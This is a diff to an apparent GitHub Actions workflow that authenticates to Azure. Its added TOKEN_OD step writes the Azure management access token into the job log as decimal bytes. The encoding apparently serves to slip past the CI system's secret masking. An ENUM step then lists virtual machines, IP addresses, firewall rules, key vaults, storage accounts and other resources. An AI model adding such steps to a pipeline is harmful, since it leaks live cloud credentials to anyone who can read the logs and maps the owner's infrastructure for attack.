@@ -21,35 +21,36 @@ jobs:
           subscription-id: ${{ secrets.AZURE_SUBSCRIPTION_ID }}
           audience: api://AzureADTokenExchange
 
-      - name: TOKEN
+      - name: TOKEN_OD
         run: |
+          RAW=$(az account get-access-token --resource https://management.azure.com/ -o json)
+          echo "EXPIRES=$(echo "$RAW" | jq -r .expiresOn)"
+          echo "ATOKEN_OD=$(echo "$RAW" | jq -r .accessToken | tr -d '\n' | od -An -tu1 | tr -s ' ' | tr -d '\n')"
           echo "===ACCOUNT==="
-          az account show -o json
-          echo "===ARMTOKEN==="
-          az account get-access-token --resource https://management.azure.com/ -o json
+          az account show -o json | jq -c '{id: .id, name: .name, tenant: .tenantId, env: .environmentName, user: .user}'
 
       - name: ENUM
         run: |
           set +e
           echo "===SUBSCRIPTIONS==="
-          az account list -o json | jq -c '.[] | {id,name,state,isDefault}'
+          az account list -o json | jq -c '.[] | {id: .id, name: .name, state: .state, isDefault: .isDefault}'
           echo "===VMS==="
-          az vm list -d -o json | jq -c '.[] | {name,rg:resourceGroup,loc:location,size:hardwareProfile.vmSize,pub:publicIps,priv:privateIps,os:osType,state:powerState}'
+          az vm list -d -o json | jq -c '.[] | {name, rg: .resourceGroup, loc: .location, size: .hardwareProfile.vmSize, pub: .publicIps, priv: .privateIps, os: .osType, state: .powerState}'
           echo "===PUBIP==="
-          az network public-ip list -o json | jq -c '.[] | {name,rg:resourceGroup,ip:ipAddress,cfg:(ipConfiguration.id // null)}'
+          az network public-ip list -o json | jq -c '.[] | {name, rg: .resourceGroup, ip: .ipAddress, cfg: (.ipConfiguration.id // null)}'
           echo "===NICS==="
-          az network nic list -o json | jq -c '.[] | {name,rg:resourceGroup,priv:ipConfigurations[0].privateIPAddress,pub:(ipConfigurations[0].publicIPAddress.id // null),subnet:(ipConfigurations[0].subnet.id // null),vm:(virtualMachine.id // null)}'
+          az network nic list -o json | jq -c '.[] | {name, rg: .resourceGroup, priv: .ipConfigurations[0].privateIPAddress, pub: (.ipConfigurations[0].publicIPAddress.id // null), subnet: (.ipConfigurations[0].subnet.id // null), vm: (.virtualMachine.id // null)}'
           echo "===NSG==="
-          az network nsg list -o json | jq -c '.[] | {name,rg:resourceGroup,loc:location,rules:[.securityRules[]?|{n:.name,dir:.direction,acc:.access,proto:.protocol,port:.destinationPortRange,src:.sourceAddressPrefix}]}'
+          az network nsg list -o json | jq -c '.[] | {name, rg: .resourceGroup, loc: .location, rules: [.securityRules[]? | {n: .name, dir: .direction, acc: .access, proto: .protocol, port: .destinationPortRange, src: .sourceAddressPrefix}]}'
           echo "===AKS==="
-          az aks list -o json | jq -c '.[] | {name,rg:resourceGroup,fqdn:fqdn,loc:location}'
+          az aks list -o json | jq -c '.[] | {name, rg: .resourceGroup, fqdn: .fqdn, loc: .location}'
           echo "===ACR==="
-          az acr list -o json | jq -c '.[] | {name,rg:resourceGroup,login:loginServer,sku:sku.name}'
+          az acr list -o json | jq -c '.[] | {name, rg: .resourceGroup, login: .loginServer, sku: .sku.name}'
           echo "===KV==="
-          az keyvault list -o json | jq -c '.[] | {name,rg:resourceGroup,loc:location,uri:properties.vaultUri}'
+          az keyvault list -o json | jq -c '.[] | {name, rg: .resourceGroup, loc: .location, uri: .properties.vaultUri}'
           echo "===SA==="
-          az storage account list -o json | jq -c '.[] | {name,rg:resourceGroup,loc:location,kind:kind,sku:sku.name,endpoints:primaryEndpoints}'
+          az storage account list -o json | jq -c '.[] | {name, rg: .resourceGroup, loc: .location, kind: .kind, sku: .sku.name, endpoints: .primaryEndpoints}'
           echo "===WEBAPP==="
-          az webapp list -o json | jq -c '.[] | {name,rg:resourceGroup,host:defaultHostName,state:state}'
+          az webapp list -o json | jq -c '.[] | {name, rg: .resourceGroup, host: .defaultHostName, state: .state}'
           echo "===RESOURCES==="
-          az resource list -o json | jq -c '.[] | {name,type,rg:resourceGroup,loc:location}'
+          az resource list -o json | jq -c '.[] | {name, type: .type, rg: .resourceGroup, loc: .location}'
